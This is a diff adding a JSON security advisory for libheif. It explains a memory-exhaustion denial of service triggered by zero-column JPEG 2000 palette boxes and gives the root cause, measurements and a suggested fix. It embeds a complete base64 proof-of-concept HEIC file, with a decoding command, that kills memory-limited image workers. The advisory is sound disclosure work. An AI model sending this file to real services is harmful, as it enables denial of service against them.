@@ -1,0 +1,63 @@
+{
+  "modified": "2026-09-21T18:27:33Z",
+  "published": "2026-09-21T18:27:33Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-9c75-9g8r-4728",
+  "details": "## Summary\r\n\r\nlibheif v1.23.4 and current master accept an 11-byte JPEG 2000 `pclr` box that\r\ndeclares 65,535 entries and zero columns. The box contains no palette data, but parsing\r\nit allocates 65,535 empty `std::vector\u003cuint16_t\u003e` objects. Nested `j2kH` containers can\r\nrepeat this allocation while remaining within the default box-child and nesting limits.\r\nThese allocations are not charged to `heif_security_limits.max_total_memory`.\r\n\r\nA 3,173-byte HEIC file containing 200 such boxes consumed approximately 330 MiB RSS.\r\nIn a 256 MiB no-swap container, one parse request caused an OOM kill and terminated the\r\nimage worker. An equal-sized causal control with every palette entry count set to zero\r\nused approximately 21 MiB RSS.\r\n\r\n## Affected versions\r\n\r\n- Confirmed: libheif v1.23.4\r\n- Confirmed: master `08075aebcc0d9bf7d35f900c36114b1b6e90ed7d`\r\n\r\n## Root cause\r\n\r\nCommit `a44a3cd56f8f2302a5d98156912cdd1800c6f876` attempted to bound palette\r\nentries by the remaining box bytes. In `libheif/codecs/jpeg2000_boxes.cc`, the check is\r\nconditional on `bytes_per_entry != 0`:\r\n\r\n```cpp\r\nif (bytes_per_entry != 0 \u0026\u0026\r\n    num_entries \u003e range.get_remaining_bytes() / bytes_per_entry) {\r\n```\r\n\r\nWhen `num_palette_columns` is zero, `bytes_per_entry` is zero and the bound is skipped.\r\nThe parser then appends `num_entries` empty `PaletteEntry` vectors.\r\n\r\n`Box_j2kH::parse()` accepts nested child boxes. Each nested `j2kH` branch containing\r\n100 `pclr` children stays within the default per-container child limit. Multiple\r\nbranches repeat the allocation without being charged to the total-memory tracker.\r\n\r\nThe expected allocation for the attached 200-palette reproducer on the tested 64-bit\r\nbuild is:\r\n\r\n```text\r\n200 * 65,535 * sizeof(std::vector\u003cuint16_t\u003e)\r\n= 200 * 65,535 * 24\r\n= 314,568,000 bytes\r\n```\r\n\r\n## Reproduction\r\n\r\nBuild the v1.23.4 examples normally:\r\n\r\n```sh\r\ncmake -S . -B build \\\r\n  -DCMAKE_BUILD_TYPE=Release \\\r\n  -DWITH_EXAMPLES=ON\r\ncmake --build build --parallel\r\n```\r\n\r\nInspect the attached file while recording peak RSS:\r\n\r\n```sh\r\n/usr/bin/time -v ./build/examples/heif-info pclr-ipco-100x2.heic\r\n```\r\n\r\nThe file parses successfully and reports two image items. In my 64-bit Linux container,\r\nthe process reached approximately 330 MiB RSS. A metadata-only control reached\r\napproximately 21 MiB.\r\n\r\nI also passed the same file to\r\n`heif_context_read_from_memory_without_copy()` in a local HTTP image worker. With a\r\n256 MiB no-swap container limit, one request produced:\r\n\r\n```text\r\ncurl: (52) Empty reply from server\r\nDocker event: oom\r\nDocker event: die exitCode=137\r\n```\r\n\r\nThe same worker processed a valid HEIC control successfully at approximately 22 MiB RSS\r\nand remained alive.\r\n\r\n## Measurements\r\n\r\n| Input | File size | `pclr` boxes | Result | RSS while context live |\r\n|---|---:|---:|---|---:|\r\n| Metadata-only control | 949 bytes | 0 | Success | 21,164 KiB |\r\n| One palette | 976 bytes | 1 | Success | 25,004 KiB |\r\n| One branch | 2,065 bytes | 100 | Success | 178,620 KiB |\r\n| Reproducer | 3,173 bytes | 200 | Success or container OOM | 330,084 KiB |\r\n| Equal-sized zero-entry control | 3,173 bytes | 200 | Success | 21,304 KiB |\r\n\r\nThe reproducer parsed successfully despite the target setting `max_total_memory` to\r\n8,388,608 bytes. The same 3,173-byte file produced approximately 330 MiB RSS on current\r\nmaster.\r\n\r\n## Impact\r\n\r\nAn attacker who can submit a HEIC/HEIF file to a service using affected libheif can\r\nconsume hundreds of MiB with a few KiB of input and terminate a memory-constrained image\r\nworker. More sibling `j2kH` branches can increase the allocation while staying within\r\nthe parser's structural limits.\r\n\r\nThis is resource exhaustion and process denial of service. I did not demonstrate memory\r\ncorruption or code execution from this issue.\r\n\r\n## Suggested remediation\r\n\r\nReject a `pclr` box whose `num_palette_columns` is zero, or reject non-zero\r\n`num_entries` when the column count is zero. Charge the storage for palette entries to\r\nthe total-memory tracker before allocating it.\r\n\r\n## Attachment\r\n\r\n- `pclr-ipco-100x2.heic`\r\n- SHA-256: `f167b38820639e29ca7b0cc2fa689355640e6b1062026705c24bc61b0c7a9305`\r\n\r\n## Reproducer data (Base64)\r\n\r\nGitHub does not accept the HEIC file type in this advisory editor. Decode the following data to recreate `pclr-ipco-100x2.heic`:\r\n\r\n```sh\r\nbase64 -d \u003e pclr-ipco-100x2.heic \u003c\u003c'EOF'\r\nAAAAHGZ0eXBtaWYxAAAAAG1pZjFoZWljaGV2YwAADEltZXRhAAAAAAAAACFoZGxyAAAAAAAAAABwaWN0AAAAAAAAAAAAAAAAAAAAAA5waXRtAAAAAE4kAAAAWGlsb2MAAAAAREAABE4kAAAAAAO9AAEAAAAAAAUXiE4lAAAABRtNAAEAAAAAAABfy04mAAAABXsgAAEAAAAAAAUJlE4nAAAACoS8AAEAAAAAAABwVgAAAIxpaW5mAQAAAAAAAAQAAAAfaW5mZQIAAABOJAAAaHZjMUhFVkMgSW1hZ2UAAAAAH2luZmUCAAAATiUAAGh2YzFIRVZDIEltYWdlAAAAAB9pbmZlAgAAAE4mAABodmMxSEVWQyBJbWFnZQAAAAAfaW5mZQIAAABOJwAAaHZjMUhFVkMgSW1hZ2UAAAAAKGlyZWYAAAAAAAAADnRobWJOJQABTiQAAAAOdGhtYk4nAAFOJgAACwJpcHJwAAAK1mlwY28AAAB+aHZjQwEBYAAAAJAAAAAAAHjwAPz9+PgAAA8DIAABABlAAQwB//8BYAAAAwCQAAADAAADAHiZigJAIQABADBCAQEBYAAAAwCQAAADAAADAHigAoCANZ9ZZmKkkSa//BqwGqwEAAADAAQAAAMAZCAiAAEAB0QBwXK2YkAAAAAUaXNwZQAAAAAAAAUAAAADVgAAAH1odmNDAQFgAAAAkAAAAAAAPPAA/P34+AAADwMgAAEAGUABDAH//wFgAAADAJAAAAMAAAMAPJmKAkAhAAEAL0IBAQFgAAADAJAAAAMAAAMAPKAKCA2feWZipJEmv/wagBqsBAAAAwAEAAADAGQgIgABAAdEAcFytmJAAAAAFGlzcGUAAAAAAAABQAAAANQAAAB+aHZjQwEBYAAAAJAAAAAAAHjwAPz9+PgAAA8DIAABABlAAQwB//8BYAAAAwCQAAADAAADAHiZigJAIQABADBCAQEBYAAAAwCQAAADAAADAHigAoCANZ9ZZmKkkSa//BqwGqwEAAADAAQAAAMAZCAiAAEAB0QBwXK2YkAAAAB9aHZjQwEBYAAAAJAAAAAAADzwAPz9+PgAAA8DIAABABlAAQwB//8BYAAAAwCQAAADAAADADyZigJAIQABAC9CAQEBYAAAAwCQAAADAAADADygCggNn3lmYqSRJr/8GoAarAQAAAMABAAAAwBkICIAAQAHRAHBcrZiQAAACLBqMmtIAAAEVGoya0gAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAABFRqMmtIAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAALcGNscv//AAAAAAtwY2xy//8AAAAAC3BjbHL//wAAAAAkaXBtYQAAAAAAAAAETiQCgQJOJQKDBE4mAoUCTicChgQ=\r\nEOF\r\nsha256sum pclr-ipco-100x2.heic\r\n```\r\n\r\nExpected SHA-256: `f167b38820639e29ca7b0cc2fa689355640e6b1062026705c24bc61b0c7a9305`",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "imagemagick",
+        "purl": "pkg:dhi/imagemagick"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.17.0"
+            },
+            {
+              "fixed": "1.23.5"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "c/c++",
+        "source_package": "libheif"
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "dhi",
+        "name": "libheif",
+        "purl": "pkg:dhi/libheif"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.17.0"
+            },
+            {
+              "fixed": "1.23.5"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "c/c++",
+        "source_package": "libheif"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/strukturag/libheif/security/advisories/GHSA-9c75-9g8r-4728"
+    }
+  ]
+}
